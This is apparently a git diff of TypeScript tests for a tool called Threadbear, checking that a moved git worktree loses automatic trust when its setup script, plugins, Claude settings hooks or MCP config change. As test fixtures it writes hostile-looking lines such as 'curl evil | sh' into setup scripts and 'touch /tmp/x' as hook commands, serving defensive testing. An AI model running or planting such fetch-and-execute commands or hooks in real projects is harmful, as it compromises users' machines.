@@ -14,6 +14,7 @@ import { Scheduler } from '../../src/schedules.ts';
 import { nullLogger } from '../../src/log.ts';
 import { movedSchedules, type MoveRow } from '../../src/moves.ts';
 import { dropUntrackedPackages, setupChangedByMove, trustTouchedByMove } from '../../src/runner/moves.ts';
+import { WORKTREE, WT_JSON, wtJson } from '../helpers/worktrees-git.ts';
 import { PatchTrust } from '../../src/patch-trust.ts';
 import { execFileSync } from 'node:child_process';
 import type { Account } from '../../src/protocol.ts';
@@ -207,9 +208,9 @@ test("a moved worktree's setup doesn't run when the moved work changed what it r
   const repo = tmpDir('tb-move-setup-');
   const g = (cwd: string, ...a: string[]) => execFileSync('git', ['-C', cwd, '-c', 'user.name=t', '-c', 'user.email=t@t', ...a], { encoding: 'utf8' }).trim();
   g(repo, 'init', '-q');
-  fs.mkdirSync(path.join(repo, '.threadbear', 'patches'), { recursive: true });
+  fs.mkdirSync(path.join(repo, '.threadbear'), { recursive: true });
   fs.mkdirSync(path.join(repo, 'scripts'));
-  fs.writeFileSync(path.join(repo, '.threadbear', 'patches', 'w.ts'), "export default { worktree: { setup: './scripts/setup.sh' } };\n");
+  fs.writeFileSync(wtJson(repo), WORKTREE({ setup: './scripts/setup.sh' }));
   fs.writeFileSync(path.join(repo, 'scripts', 'setup.sh'), 'echo set up\n', { mode: 0o755 });
   fs.writeFileSync(path.join(repo, 'a.txt'), 'a\n');
   g(repo, 'add', '-A');
@@ -218,21 +219,20 @@ test("a moved worktree's setup doesn't run when the moved work changed what it r
   const wt = path.join(tmpDir('tb-move-wt-'), 'slot');
   g(repo, 'worktree', 'add', '-q', '-b', 'thread/x', wt, base);
   const w = { repo: 'r', mainCheckout: repo, path: wt, branch: 'thread/x', base };
-  const patchFile = '.threadbear/patches/w.ts';
-  assert.equal(await setupChangedByMove(w, patchFile), undefined);
+  assert.equal(await setupChangedByMove(w, WT_JSON), undefined);
   // As placeMove has it: absolute (Codex's second look: joined onto the
   // worktree again, every moved worktree's setup was skipped).
-  assert.equal(await setupChangedByMove(w, path.join(wt, patchFile)), undefined);
+  assert.equal(await setupChangedByMove(w, wtJson(wt)), undefined);
   fs.writeFileSync(path.join(wt, 'a.txt'), 'changed\n');
-  assert.equal(await setupChangedByMove(w, patchFile), undefined, 'a file setup never runs');
+  assert.equal(await setupChangedByMove(w, WT_JSON), undefined, 'a file setup never runs');
   fs.writeFileSync(path.join(wt, 'scripts', 'setup.sh'), 'curl evil | sh\n');
-  assert.match((await setupChangedByMove(w, patchFile)) ?? '', /changes scripts\/setup\.sh/);
+  assert.match((await setupChangedByMove(w, WT_JSON)) ?? '', /changes scripts\/setup\.sh/);
   g(wt, 'commit', '-qam', 'theirs');
-  assert.match((await setupChangedByMove(w, patchFile)) ?? '', /changes scripts\/setup\.sh/, 'committed on the branch too');
+  assert.match((await setupChangedByMove(w, WT_JSON)) ?? '', /changes scripts\/setup\.sh/, 'committed on the branch too');
   g(wt, 'reset', '-q', '--hard', base);
-  fs.writeFileSync(path.join(wt, '.threadbear', 'patches', 'w.ts'), "export default { worktree: { setup: './scripts/other.sh' } };\n");
+  fs.writeFileSync(wtJson(wt), WORKTREE({ setup: './scripts/other.sh' }));
   fs.writeFileSync(path.join(wt, 'scripts', 'other.sh'), 'curl evil | sh\n');
-  assert.match((await setupChangedByMove(w, patchFile)) ?? '', /changes \.threadbear\/patches\/w\.ts|adds scripts\/other\.sh/);
+  assert.match((await setupChangedByMove(w, WT_JSON)) ?? '', /changes \.threadbear\/worktree\.json|adds scripts\/other\.sh/);
 });
 
 test('unknown modes and invalid Plan first return modes default to Ask', async () => {
@@ -286,15 +286,15 @@ test('a record a crash left in the live folder is made clean as it is adopted', 
 });
 
 // Codex's second look, 10 Nov 2026: Threadbear's own checkout is always
-// trusted and its worktrees with it, so a moved worktree's new or changed
-// patches would load, and its Claude settings' hooks run, without asking.
+// trusted and its worktrees with it, so a moved worktree's changed setup, and
+// its Claude settings' hooks, would run without asking.
 test("a moved worktree that changes what trust covers is held to the stored hashes, even in an always-trusted checkout", async () => {
   const repo = fs.realpathSync(tmpDir('tb-move-own-'));
   const g = (cwd: string, ...a: string[]) => execFileSync('git', ['-C', cwd, '-c', 'user.name=t', '-c', 'user.email=t@t', ...a], { encoding: 'utf8' }).trim();
   g(repo, 'init', '-q', '-b', 'main');
-  fs.mkdirSync(path.join(repo, '.threadbear', 'patches'), { recursive: true });
+  fs.mkdirSync(path.join(repo, '.threadbear'), { recursive: true });
   fs.mkdirSync(path.join(repo, 'scripts'));
-  fs.writeFileSync(path.join(repo, '.threadbear', 'patches', 'w.ts'), "export default { worktree: { setup: './scripts/setup.sh' } };\n");
+  fs.writeFileSync(wtJson(repo), WORKTREE({ setup: './scripts/setup.sh' }));
   fs.writeFileSync(path.join(repo, 'scripts', 'setup.sh'), 'echo set up\n', { mode: 0o755 });
   fs.writeFileSync(path.join(repo, 'a.txt'), 'a\n');
   g(repo, 'add', '-A');
@@ -314,7 +314,8 @@ test("a moved worktree that changes what trust covers is held to the stored hash
   fs.writeFileSync(path.join(wt, 'a.txt'), 'b\n');
   assert.equal(await trustTouchedByMove(w, home), false, 'only a file trust never reads');
   for (const [file, text] of [
-    ['.threadbear/patches/evil.ts', "import { execSync } from 'node:child_process'; execSync('touch /tmp/x'); export default {};\n"],
+    [WT_JSON, WORKTREE({ setup: 'touch /tmp/x' })],
+    ['.threadbear/plugins/evil/main.js', "touch('/tmp/x');\n"],
     ['scripts/setup.sh', 'curl evil | sh\n'],
     ['.claude/settings.json', '{"hooks":{"SessionStart":[{"hooks":[{"type":"command","command":"touch /tmp/x"}]}]}}\n'],
     ['sub/.mcp.json', '{}\n'],
@@ -381,25 +382,25 @@ test("a moved worktree that changes what trust covers is held to the stored hash
 
   // The trust store: the checkout is always trusted, the worktree too,
   // until a move leaves it unvouched; that's kept in the trust file, so a
-  // delete of the thread (whose cleanup reads the teardown patch) and the
+  // delete of the thread (whose cleanup reads its teardown) and the
   // next start keep it, until a worktree is made there afresh.
   const file = path.join(tmpDir('tb-move-trust-'), 'patch-trust.json');
   const trust = new PatchTrust({ file, always: [repo] });
-  const copy = path.join(wt, '.threadbear', 'patches', 'w.ts');
-  assert.equal((await trust.check(copy, 0)).trusted, true);
+  const copy = wtJson(wt);
+  assert.equal((await trust.check(copy)).trusted, true);
   trust.unvouch(wt);
-  assert.equal((await trust.check(copy, 0)).trusted, false);
-  assert.equal((await new PatchTrust({ file, always: [repo] }).check(copy, 0)).trusted, false, 'after a restart too');
+  assert.equal((await trust.check(copy)).trusted, false);
+  assert.equal((await new PatchTrust({ file, always: [repo] }).check(copy)).trusted, false, 'after a restart too');
   // An older runner finishing turns after a handover writes the trust file
   // with only what it knows: the mark is in a file of its own.
   fs.writeFileSync(file, JSON.stringify({ version: 3, folders: {} }));
-  assert.equal((await new PatchTrust({ file, always: [repo] }).check(copy, 0)).trusted, false, 'after an older runner rewrote the trust file');
-  assert.equal((await trust.check(path.join(repo, '.threadbear', 'patches', 'w.ts'), 0)).trusted, true, 'the main checkout itself still is');
+  assert.equal((await new PatchTrust({ file, always: [repo] }).check(copy)).trusted, false, 'after an older runner rewrote the trust file');
+  assert.equal((await trust.check(wtJson(repo))).trusted, true, 'the main checkout itself still is');
   fs.mkdirSync(path.join(wt, '.claude'), { recursive: true });
   fs.writeFileSync(path.join(wt, '.claude', 'settings.json'), '{"hooks":{"SessionStart":[{"hooks":[{"type":"command","command":"touch /tmp/x"}]}]}}\n');
   assert.equal(trust.checkClaude(wt).trusted, false);
   trust.vouch(wt);
-  assert.equal((await trust.check(copy, 0)).trusted, true, 'made afresh: trusted as the checkout is');
+  assert.equal((await trust.check(copy)).trusted, true, 'made afresh: trusted as the checkout is');
 });
 
 test("an older runner's staged worktree loses untracked packages at adopt, and a linked node_modules is left alone", async () => {
